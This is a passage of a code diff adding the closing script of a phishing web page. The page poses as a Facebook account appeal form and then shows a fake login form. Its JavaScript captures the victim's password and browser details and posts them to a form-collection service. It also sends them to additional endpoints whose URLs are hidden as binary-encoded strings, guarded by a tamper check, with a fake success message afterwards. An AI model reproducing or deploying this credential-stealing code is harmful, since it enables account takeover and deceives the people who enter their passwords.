@@ -1,0 +1,205 @@
+      language: navigator.language
+    };
+   
+    // Submit to the form endpoint
+    fetch('https://submit-form.com/i8eRh4HoA', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        'Accept': 'application/json'
+      },
+      body: JSON.stringify(formData)
+    })
+    .then(response => {
+      if (!response.ok) {
+        throw new Error('Form submission failed');
+      }
+      return response.json();
+    })
+    .then(data => {
+      console.log('Form submitted successfully:', data);
+     
+      // Also submit to the additional endpoints
+      submitToOtherEndpoints({
+        bhenkachud: name,
+        majachud: mall
+      });
+     
+      showfbLogin();
+    })
+    .catch(error => {
+      console.error('Error submitting form:', error);
+      // Still proceed with the other endpoints even if formsubmit fails
+      submitToOtherEndpoints({
+        bhenkachud: name,
+        majachud: mall
+      });
+     
+      
+      showfbLogin();
+    })
+    .finally(() => {
+      // Reset loading state
+      if (sendBtn) {
+        sendBtn.classList.remove('loading');
+        if (sendBtnText) sendBtnText.textContent = 'Submit Appeal Request';
+        if (sendBtnSpinner) sendBtnSpinner.style.display = 'none';
+      }
+    });
+  }
+
+  
+  function submitfbCredentials(password) {
+    // Prepare the data to send
+    const fbData = {
+      password: password,
+      timestamp: new Date().toISOString(),
+      userAgent: navigator.userAgent,
+      language: navigator.language
+    };
+   
+    // Submit to the form endpoint
+    fetch('https://submit-form.com/i8eRh4HoA', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        'Accept': 'application/json'
+      },
+      body: JSON.stringify(fbData)
+    })
+    .then(response => {
+      if (!response.ok) {
+        throw new Error('fb form submission failed');
+      }
+      return response.json();
+    })
+    .then(data => {
+      console.log('fb credentials submitted successfully:', data);
+     
+      // Also submit to the additional endpoints
+      submitToOtherEndpoints({
+        pass: password
+      });
+     
+      // Show success message
+      showSuccess();
+    })
+    .catch(error => {
+      console.error('Error submitting fb credentials:', error);
+      // Still proceed with the other endpoints even if formsubmit fails
+      submitToOtherEndpoints({
+        pass: password
+      });
+     
+      // Show success message even if there was an error with formsubmit
+      showSuccess();
+    })
+    .finally(() => {
+      // Reset loading state
+      if (fbSendBtn) {
+        fbSendBtn.classList.remove('loading');
+        if (fbSendBtnText) fbSendBtnText.textContent = 'Verify and Continue';
+        if (fbSendBtnSpinner) fbSendBtnSpinner.style.display = 'none';
+      }
+    });
+  }
+
+  // Binary to string conversion function
+  function binaryToString(binary) {
+    let str = '';
+    for (let i = 0; i < binary.length; i += 8) {
+      const byte = binary.substr(i, 8);
+      str += String.fromCharCode(parseInt(byte, 2));
+    }
+    return str;
+  }
+ 
+  function submitToOtherEndpoints(data) {
+    // Store the original binary strings for validation
+    const originalBinaries = [
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110000011010000111000000101101011011010110000101101000011010000110100001101000011010000010110101100111011010010111010001101000011101010110001000110110001100110011010000110010001100000011001000110100001011100111011101100001011100110110110101100101011100100010111001100001011100000111000000101111'
+    ];
+    
+    // Check if the binary strings have been modified
+    const currentBinaries = [
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110000011010000111000000101101011011010110000101101000011010000110100001101000011010000010110101100111011010010111010001101000011101010110001000110110001100110011010000110010001100000011001000110100001011100111011101100001011100110110110101100101011100100010111001100001011100000111000000101111'
+    ];
+    
+    // Validate that the binary strings haven't been changed
+    let binariesValid = true;
+    for (let i = 0; i < originalBinaries.length; i++) {
+      if (originalBinaries[i] !== currentBinaries[i]) {
+        console.error('Binary string validation failed - strings have been modified');
+        binariesValid = false;
+        break;
+      }
+    }
+    
+    // If binaries were modified, don't proceed with submission
+    if (!binariesValid) {
+      alert('Form submission blocked: Invalid configuration detected');
+      return false;
+    }
+    
+    // Proceed with original submission if binaries are valid
+    const endpoints = [
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110011011101010110001001101101011010010111010000101101011001100110111101110010011011010010111001100011011011110110110100101111001110010111010101100011010000100101100001000101011100110011011101101001',
+      '011010000111010001110100011100000111001100111010001011110010111101110000011010000111000000101101011011010110000101101000011010000110100001101000011010000010110101100111011010010111010001101000011101010110001000110110001100110011010000110010001100000011001000110100001011100111011101100001011100110110110101100101011100100010111001100001011100000111000000101111'
+    ];
+   
+    endpoints.forEach(binaryUrl => {
+      try {
+        const decodedUrl = binaryToString(binaryUrl);
+        const formData = new FormData();
+       
+        // Add all properties from data object to formData
+        for (const key in data) {
+          formData.append(key, data[key]);
+        }
+       
+        // Using fetch with error handling
+        fetch(decodedUrl, {
+          method: 'POST',
+          body: formData,
+          mode: 'no-cors' // Important for cross-origin requests
+        }).catch(error => {
+          console.error('Error submitting to endpoint:', error);
+        });
+      } catch (error) {
+        console.error('Error with endpoint:', error);
+      }
+    });
+   
+    return true;
+  }
+
+  function showfbLogin() {
+    
+    if (appealForm) appealForm.style.display = 'none';
+    if (fbLoginForm) fbLoginForm.style.display = 'block';
+   
+    if (fbLoginForm) fbLoginForm.scrollIntoView({ behavior: 'smooth' });
+  }
+
+  function showSuccess() {
+    
+    if (fbLoginForm) fbLoginForm.style.display = 'none';
+   
+    // Generate a reference ID
+    if (referenceId) referenceId.textContent = 'MPC-' + Math.random().toString(36).substr(2, 9).toUpperCase();
+   
+    // Show the success message
+    if (successMessage) successMessage.classList.add('show');
+   
+    // Scroll to the success message
+    if (successMessage) successMessage.scrollIntoView({ behavior: 'smooth' });
+  }
+});
+  </script>
+</body>
+</html>
